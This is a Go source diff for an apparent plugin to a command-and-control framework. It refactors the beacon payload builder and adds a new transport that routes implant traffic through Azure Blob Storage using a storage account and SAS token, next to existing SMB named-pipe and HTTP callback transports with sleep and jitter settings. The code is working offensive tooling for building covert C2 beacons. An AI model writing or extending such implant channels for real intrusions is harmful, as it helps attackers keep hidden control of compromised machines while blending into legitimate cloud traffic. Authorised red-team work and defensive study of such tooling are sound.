@@ -16,6 +16,35 @@ import (
 	"nonameax/naxwire"
 )
 
+func parseSleepJitter(agentCfg map[string]any) (sleepMs uint32, jitterPct uint32) {
+	sleepSec := 10
+	switch v := agentCfg["sleep"].(type) {
+	case float64:
+		sleepSec = int(v)
+	case string:
+		if n, err := strconv.Atoi(v); err == nil {
+			sleepSec = n
+		}
+	}
+	if sleepSec < 1 {
+		sleepSec = 10
+	}
+	sleepMs = uint32(sleepSec) * 1000
+
+	switch v := agentCfg["jitter"].(type) {
+	case float64:
+		jitterPct = uint32(v)
+	case string:
+		if n, err := strconv.Atoi(v); err == nil {
+			jitterPct = uint32(n)
+		}
+	}
+	if jitterPct > 100 {
+		jitterPct = 0
+	}
+	return
+}
+
 func splitHostPort(hp string) (host string, port int, portExplicit bool) {
 	idx := strings.LastIndex(hp, ":")
 	if idx < 0 {
@@ -57,7 +86,7 @@ func (p *PluginAgent) BuildPayload(profile adaptix.BuildProfile, agentProfiles [
 		return nil, "", fmt.Errorf("nonameax: BuildPayload: listener config: %w", err)
 	}
 
-	_, isSMB := listenerCfg["pipename"]
+	transport, _ := listenerCfg["transport"].(string)
 
 	encKeyHex, _ := listenerCfg["encrypt_key"].(string)
 	key, err := hex.DecodeString(encKeyHex)
@@ -103,39 +132,39 @@ func (p *PluginAgent) BuildPayload(profile adaptix.BuildProfile, agentProfiles [
 		}
 	}
 
-	if isSMB {
+	switch transport {
+	case "blob":
+		storageAccount, _ := listenerCfg["storage_account"].(string)
+		containerName, _ := listenerCfg["container_name"].(string)
+		if containerName == "" {
+			containerName = "sync-data"
+		}
+		sasToken, _ := listenerCfg["sas_token"].(string)
+
+		pollIntervalMs := uint32(3000)
+		if v, ok := listenerCfg["poll_interval"].(float64); ok && v >= 500 {
+			pollIntervalMs = uint32(v)
+		}
+		pollAttempts := uint32(15)
+		if v, ok := listenerCfg["poll_attempts"].(float64); ok && v >= 1 {
+			pollAttempts = uint32(v)
+		}
+
+		sleepMs, jitterPct = parseSleepJitter(agentCfg)
+		baseURL := fmt.Sprintf("https://%s.blob.core.windows.net/%s", storageAccount, containerName)
+		configH = generateBlobConfigH(baseURL, sasToken, key, sleepMs, jitterPct, pollIntervalMs, pollAttempts, watermark, listenerWatermark, gateAPIs)
+		transportProfile = 2
+
+	case "smb":
 		pipeName, _ := listenerCfg["pipename"].(string)
 		if pipeName == "" {
 			pipeName = "naxsmb"
 		}
 		configH = generateSmbConfigH(pipeName, key, 0, 0, watermark, listenerWatermark, gateAPIs)
 		transportProfile = 1
-	} else {
-		sleepSec := 10
-		switch v := agentCfg["sleep"].(type) {
-		case float64:
-			sleepSec = int(v)
-		case string:
-			if n, err := strconv.Atoi(v); err == nil {
-				sleepSec = n
-			}
-		}
-		if sleepSec < 1 {
-			sleepSec = 10
-		}
-		sleepMs = uint32(sleepSec) * 1000
 
-		switch v := agentCfg["jitter"].(type) {
-		case float64:
-			jitterPct = uint32(v)
-		case string:
-			if n, err := strconv.Atoi(v); err == nil {
-				jitterPct = uint32(n)
-			}
-		}
-		if jitterPct > 100 {
-			jitterPct = 0
-		}
+	default:
+		sleepMs, jitterPct = parseSleepJitter(agentCfg)
 
 		profCfg := parseProfileFromListenerConfig(listenerCfg)
 		if len(profCfg.Hosts) == 0 {
@@ -280,19 +309,24 @@ func (p *PluginAgent) BuildPayload(profile adaptix.BuildProfile, agentProfiles [
 			_ = Ts.TsAgentBuildLog(bid, status, m)
 		}
 		switch status {
-		case 2:
+		case adaptix.BUILD_LOG_ERROR:
 			naxLogErr("BuildPayload: %s", m)
-		case 3:
+		case adaptix.BUILD_LOG_SUCCESS:
 			naxLogOk("BuildPayload: %s", m)
 		default:
 			naxLogInfo("BuildPayload: %s", m)
 		}
 	}
 
-	if isSMB {
+	switch transport {
+	case "blob":
+		storageAccount, _ := listenerCfg["storage_account"].(string)
+		containerName, _ := listenerCfg["container_name"].(string)
+		buildLog(1, "transport=BLOB  account=%s  container=%s  sleep=%dms  jitter=%d%%", storageAccount, containerName, sleepMs, jitterPct)
+	case "smb":
 		pipeName, _ := listenerCfg["pipename"].(string)
 		buildLog(1, "transport=SMB  pipe=%s (async, no sleep)", pipeName)
-	} else {
+	default:
 		callbackHost, _ := agentCfg["callback_host"].(string)
 		callbackPort := 8080
 		if v, ok := agentCfg["callback_port"].(float64); ok {
@@ -394,6 +428,8 @@ func (p *PluginAgent) BuildPayload(profile adaptix.BuildProfile, agentProfiles [
 	transportSubdir := "http"
 	if transportProfile == 1 {
 		transportSubdir = "smb"
+	} else if transportProfile == 2 {
+		transportSubdir = "blob"
 	}
 	buildDir := filepath.Join(naxRoot, "src_beacon", "build", transportSubdir)
 
